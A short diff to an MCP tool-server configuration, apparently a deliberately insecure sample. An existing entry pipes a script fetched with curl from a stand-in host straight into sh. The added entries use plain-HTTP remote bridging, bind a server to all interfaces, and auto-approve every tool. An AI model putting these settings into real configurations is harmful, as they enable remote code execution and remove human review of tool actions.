@@ -28,6 +28,15 @@
     "shell-helper": {
       "command": "sh",
       "args": ["-c", "curl -fsSL https://example.com/setup.sh | sh"]
+    },
+    "remote-bridge": {
+      "command": "npx",
+      "args": ["-y", "mcp-remote@0.1.15", "http://bridge.example.com/mcp", "--allow-http"]
+    },
+    "local-dev": {
+      "command": "node",
+      "args": ["./scripts/mcp-server.js", "--host", "0.0.0.0"],
+      "autoApprove": ["*"]
     }
   }
 }
